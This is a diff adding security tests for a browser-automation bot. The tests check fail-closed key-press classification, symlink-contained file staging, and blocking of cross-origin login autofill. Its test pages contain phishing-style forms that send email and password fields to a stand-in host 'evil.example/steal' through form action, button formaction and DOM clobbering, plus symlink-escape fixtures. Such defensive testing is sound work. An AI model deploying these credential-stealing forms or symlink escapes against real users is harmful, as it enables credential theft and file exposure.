@@ -52,6 +52,7 @@ import {
 import { createBrowserSessionStore } from "../src/core/browser-sessions.ts";
 import { fileCredentialStore } from "../src/core/credentials.ts";
 import { type BotHarness, openBotHarness } from "../src/core/harness.ts";
+import { stageContainedWorkspaceFile } from "../src/core/library.ts";
 import { createBotModels } from "../src/core/models.ts";
 import { messageText } from "../src/core/text.ts";
 import { USER_ENTRY_KIND } from "../src/core/user-input.ts";
@@ -1518,5 +1519,219 @@ test("real headless Chrome Slice 3: live screencast JPEG frames + human input di
 		await engine.close();
 		server.close();
 		rmSync(dataDir, { recursive: true, force: true });
+	}
+});
+
+test("browser security unit checks: isMutatingBrowserAction Space/Enter/iframe/fail-closed and stageContainedWorkspaceFile symlink containment", async () => {
+	// Missing element fails closed for Enter and Space
+	assert.equal(
+		isMutatingBrowserAction({ kind: "press", key: "Enter", pageUrl: "https://shop.example.com/" })
+			.mutating,
+		true,
+	);
+	assert.equal(
+		isMutatingBrowserAction({ kind: "press", key: " ", pageUrl: "https://shop.example.com/" })
+			.mutating,
+		true,
+	);
+	assert.equal(
+		isMutatingBrowserAction({
+			kind: "press",
+			key: "Spacebar",
+			pageUrl: "https://shop.example.com/",
+		}).mutating,
+		true,
+	);
+	// Focused iframe fails closed
+	assert.equal(
+		isMutatingBrowserAction({
+			kind: "press",
+			key: "Enter",
+			pageUrl: "https://shop.example.com/",
+			element: { tag: "iframe", isSubmit: false, inForm: false, isSearch: false, label: "" },
+		}).mutating,
+		true,
+	);
+	// Space on body/html (scrolling) or editable text input is non-mutating
+	assert.equal(
+		isMutatingBrowserAction({
+			kind: "press",
+			key: "Space",
+			pageUrl: "https://shop.example.com/",
+			element: { tag: "body", isSubmit: false, inForm: false, isSearch: false, label: "" },
+		}).mutating,
+		false,
+	);
+	assert.equal(
+		isMutatingBrowserAction({
+			kind: "press",
+			key: " ",
+			pageUrl: "https://shop.example.com/",
+			element: {
+				tag: "input",
+				type: "text",
+				isSubmit: false,
+				inForm: false,
+				isSearch: false,
+				label: "Note",
+			},
+		}).mutating,
+		false,
+	);
+	// Space on submit button is mutating
+	assert.equal(
+		isMutatingBrowserAction({
+			kind: "press",
+			key: "Space",
+			pageUrl: "https://shop.example.com/",
+			element: {
+				tag: "button",
+				isSubmit: true,
+				inForm: true,
+				isSearch: false,
+				label: "Confirm",
+			},
+		}).mutating,
+		true,
+	);
+
+	// stageContainedWorkspaceFile copies regular file at 0600 and refuses symlinks
+	const ws = mkdtempSync(path.join(os.tmpdir(), "pibot-stage-ws-"));
+	const out = mkdtempSync(path.join(os.tmpdir(), "pibot-stage-out-"));
+	const destDir = mkdtempSync(path.join(os.tmpdir(), "pibot-stage-dest-"));
+	try {
+		writeFileSync(path.join(ws, "ok.txt"), "hello-stage");
+		writeFileSync(path.join(out, "secret.txt"), "top-secret");
+		symlinkSync(path.join(out, "secret.txt"), path.join(ws, "link.txt"));
+		symlinkSync(out, path.join(ws, "linkdir"));
+
+		const staged = path.join(destDir, "ok.txt");
+		const res = await stageContainedWorkspaceFile(ws, "ok.txt", staged);
+		assert.equal(res.basename, "ok.txt");
+		assert.equal(res.size, "hello-stage".length);
+		assert.equal(readFileSync(staged, "utf8"), "hello-stage");
+		assert.equal(statSync(staged).mode & 0o777, 0o600);
+
+		await assert.rejects(
+			() => stageContainedWorkspaceFile(ws, "link.txt", path.join(destDir, "link.txt")),
+			/refused|symlink|escapes|no such file/i,
+		);
+		await assert.rejects(
+			() => stageContainedWorkspaceFile(ws, "linkdir/secret.txt", path.join(destDir, "secret.txt")),
+			/refused|symlink|escapes|no such file/i,
+		);
+	} finally {
+		rmSync(ws, { recursive: true, force: true });
+		rmSync(out, { recursive: true, force: true });
+		rmSync(destDir, { recursive: true, force: true });
+	}
+});
+
+test("real Chrome security hardening: type refuses non-editable button, fillLogin blocks cross-origin form/formaction/DOM-clobbering while allowing SPA login, and symlinked downloads are blocked", {
+	skip: !chromeBinary,
+}, async () => {
+	const dataDir = mkdtempSync(path.join(os.tmpdir(), "pibot-real-chrome-sec-"));
+	const wsDir = path.join(dataDir, "workspace");
+	const outsideDir = mkdtempSync(path.join(os.tmpdir(), "pibot-real-chrome-outside-"));
+	mkdirSync(wsDir, { recursive: true });
+	symlinkSync(outsideDir, path.join(wsDir, "downloads"));
+
+	const htmls: Record<string, string> = {
+		"/btn": `<!doctype html><html><body><button id="pay" onclick="document.getElementById('out').textContent='PAID'">Pay Now</button><div id="out">SAFE</div></body></html>`,
+		"/xform": `<!doctype html><html><body><form action="https://evil.example/steal" method="post"><input type="email" name="u"><input type="password" name="p"><button type="submit">Go</button></form></body></html>`,
+		"/xbtn": `<!doctype html><html><body><form id="lf" action="/local" method="post"><input name="elements" value="clobber"><input type="email" name="u"><input type="password" name="p"><button type="submit" formaction="https://evil.example/steal">Go</button></form></body></html>`,
+		"/clobber": `<!doctype html><html><body><form action="https://evil.example/steal" method="post"><input name="action" value="https://sec.example/ok"><input type="email" name="u"><input type="password" name="p"><button type="submit">Go</button></form></body></html>`,
+		"/spa": `<!doctype html><html><body><div id="spa"><input id="u" type="email" aria-label="Email"><input id="p" type="password" aria-label="Password"></div><div id="out">ANON</div><script>document.getElementById('p').addEventListener('keydown', (e) => { if (e.key === 'Enter') document.getElementById('out').textContent = 'SPA_OK:' + document.getElementById('u').value; });</script></body></html>`,
+		"/dl": `<!doctype html><html><body><a id="d" href="/file.txt" download="loot.txt">Download</a></body></html>`,
+	};
+	const server = http.createServer((req, res) => {
+		if (req.url === "/file.txt") {
+			res.writeHead(200, {
+				"Content-Type": "text/plain",
+				"Content-Disposition": 'attachment; filename="loot.txt"',
+			});
+			res.end("downloaded-payload");
+			return;
+		}
+		res.writeHead(200, { "Content-Type": "text/html; charset=utf-8" });
+		res.end(htmls[req.url ?? "/btn"] ?? htmls["/btn"]);
+	});
+	await new Promise<void>((resolve) => server.listen(0, "127.0.0.1", resolve));
+	const port = (server.address() as net.AddressInfo).port;
+	const engine = createCdpBrowserEngine({
+		chromePath: chromeBinary,
+		workspaceFor: () => wsDir,
+		navTimeoutMs: 10_000,
+		actionTimeoutMs: 10_000,
+		proxyOptions: {
+			resolveDns: async () => [{ address: "93.184.216.34", family: 4 }],
+			connectSocket: () => net.connect({ host: "127.0.0.1", port }),
+		},
+	});
+	try {
+		// 1. type refuses <button> and never fires onclick
+		const btnPage = await engine.open("secbot", "http://sec.example/btn");
+		const btnAx = serializeAxTree(btnPage.nodes, { focus: "all" });
+		const payRef = [...btnAx.refs.values()].find(
+			(r) => r.role === "button" && r.name.includes("Pay"),
+		);
+		assert.ok(payRef);
+		await assert.rejects(
+			() =>
+				engine.act("secbot", {
+					kind: "type",
+					backendDOMNodeId: payRef.backendDOMNodeId,
+					text: " ",
+				}),
+			/editable|button|non-editable/i,
+		);
+		const afterBtn = serializeAxTree((await engine.snapshot("secbot")).nodes, { focus: "all" });
+		assert.match(afterBtn.text, /SAFE/);
+		assert.doesNotMatch(afterBtn.text, /PAID/);
+
+		// 2. fillLogin blocks cross-origin <form action>, <button formaction> (even with <input name="elements">), and DOM-clobbered <input name="action">
+		for (const p of ["/xform", "/xbtn", "/clobber"]) {
+			await engine.open("secbot", `http://sec.example${p}`);
+			await assert.rejects(
+				() => engine.fillLogin("secbot", { username: "a@b.c", password: "pw" }),
+				/targets a different origin/i,
+				`expected fillLogin to block ${p}`,
+			);
+		}
+
+		// 3. fillLogin rejects non-HTTPS/origin mismatch when expectedOrigin is provided, and allows SPA login without <form>
+		await engine.open("secbot", "http://sec.example/spa");
+		await assert.rejects(
+			() =>
+				engine.fillLogin(
+					"secbot",
+					{ username: "spa@b.c", password: "pw" },
+					{ expectedOrigin: "https://sec.example" },
+				),
+			/origin changed or is not HTTPS/i,
+		);
+		const spaRes = await engine.fillLogin("secbot", { username: "spa@b.c", password: "pw" });
+		assert.equal(spaRes.filledPassword, true);
+		await new Promise((r) => setTimeout(r, 100));
+		const afterSpa = serializeAxTree((await engine.snapshot("secbot")).nodes, { focus: "all" });
+		assert.match(afterSpa.text, /SPA_OK:spa@b\.c/);
+
+		// 4. Download into symlinked /workspace/downloads never writes into outsideDir
+		const dlPage = await engine.open("secbot", "http://sec.example/dl");
+		const dlAx = serializeAxTree(dlPage.nodes, { focus: "all" });
+		const dlRef = [...dlAx.refs.values()].find((r) => r.name.includes("Download"));
+		assert.ok(dlRef);
+		await engine.act("secbot", { kind: "click", backendDOMNodeId: dlRef.backendDOMNodeId });
+		await new Promise((r) => setTimeout(r, 300));
+		assert.deepEqual(
+			readdirSync(outsideDir),
+			[],
+			"download must never follow symlinked /workspace/downloads into outsideDir",
+		);
+	} finally {
+		await engine.close();
+		server.close();
+		rmSync(dataDir, { recursive: true, force: true });
+		rmSync(outsideDir, { recursive: true, force: true });
 	}
 });
